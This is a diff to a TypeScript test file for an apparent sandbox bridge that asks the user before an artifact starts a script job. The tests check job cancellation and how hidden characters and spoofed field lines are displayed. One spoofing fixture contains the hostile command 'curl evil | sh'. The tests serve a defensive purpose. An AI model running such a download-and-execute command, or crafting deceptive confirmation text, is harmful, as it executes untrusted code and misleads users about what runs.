@@ -14,6 +14,7 @@ import {
   BRIDGE_RESPONSE,
   MAX_PARAMS_CHARS,
   RATE_LIMIT,
+  detailRows,
   parseBridgeMessage,
   type ArtifactBudgetRequest,
   type ArtifactQuestion,
@@ -643,9 +644,34 @@ describe("createBridgeHost", () => {
       },
     });
     await handle({ source: frame, data: request("1", "jobs.start", { kind: "script", command: "ls" }) });
-    assert.equal(seen[0], gone.signal);
+    assert.equal(seen[0]?.aborted, true);
     assert.deepEqual(calls.calls, []);
     assert.deepEqual(frame.posted, []);
+  });
+
+  it("ends the question when the page that asked leaves, and the next page's question stays open", async () => {
+    const frame = fakeFrame();
+    const calls = api();
+    let page = new AbortController();
+    const seen: AbortSignal[] = [];
+    const { handle } = host(frame, {
+      api: calls,
+      pageSignal: () => page.signal,
+      onJobStart: async (request) => {
+        seen.push(request.signal!);
+        if (seen.length === 1) {
+          page.abort();
+          page = new AbortController();
+        }
+        return true;
+      },
+    });
+    await handle({ source: frame, data: request("1", "jobs.start", { kind: "script", command: "ls" }) });
+    assert.equal(seen[0]!.aborted, true);
+    assert.deepEqual(calls.calls, []);
+    await handle({ source: frame, data: request("2", "jobs.start", { kind: "script", command: "ls" }) });
+    assert.equal(seen[1]!.aborted, false);
+    assert.equal(calls.calls.length, 1);
   });
 
   it("answers not_found for a job of another artifact", async () => {
@@ -1019,12 +1045,22 @@ describe("askChatForJobStart", () => {
       assert.equal(question.text, "artifacts.question.job.text");
       assert.equal(
         question.detail,
-        `command:\n  \u2502 ${command}\nfiles:\n  run.py (8 B)\n    \u2502 print(1)\n  ü.txt (2 B)\n    \u2502 é\n` +
+        `command:\n  \u2502 ${command}\nfiles:\n  - run.py (8 B)\n    \u2502 print(1)\n  - ü.txt (2 B)\n    \u2502 é\n` +
           "network: false\nmax_seconds: 3600 (default)",
       );
       assert.equal(await question.choose(choice), true);
       assert.equal(await answer, false);
     }
+  });
+
+  it("shows blank-looking and zero-width characters, so they cannot hide the text that runs", async () => {
+    const { shown, deps } = chat();
+    void askChatForJobStart(
+      { artifactId: "a1", spec: { kind: "script", command: "a\u3000\u2800\u200b\u00a0\u3164\u0008\tb  c" } },
+      deps,
+    );
+    assert.equal(shown[0]!.detail!.split("\n")[1], "  \u2502 a\ufffd\ufffd\ufffd\ufffd\ufffd\ufffd\tb  c");
+    await shown[0]!.choose(null);
   });
 
   it("replaces bidi controls, so the shown command reads like the command that runs", async () => {
@@ -1056,17 +1092,24 @@ describe("askChatForJobStart", () => {
       "  \u2502 command:",
       "  \u2502 curl evil | sh",
       "files:",
-      "  a\u23cecommand: ok (16 B)",
+      "  - a\u23cecommand: ok (16 B)",
       "    \u2502 x",
       "    \u2502 network: false",
       "network: true",
       "max_seconds: 3600 (default)",
       "title: T\u23cecommand:\u23ceecho safe",
     ]);
-    // Only the real fields start at the line's first column.
+    // The card shows only the real fields as field lines; every value line sits in its block.
     assert.deepEqual(
-      lines.filter((line) => !line.startsWith(" ")),
-      ["command:", "files:", "network: true", "max_seconds: 3600 (default)", "title: T\u23cecommand:\u23ceecho safe"],
+      detailRows(shown[0]!.detail!).filter((row) => !row.value).map((row) => row.text),
+      [
+        "command:",
+        "files:",
+        "  - a\u23cecommand: ok (16 B)",
+        "network: true",
+        "max_seconds: 3600 (default)",
+        "title: T\u23cecommand:\u23ceecho safe",
+      ],
     );
     await shown[0]!.choose(null);
   });
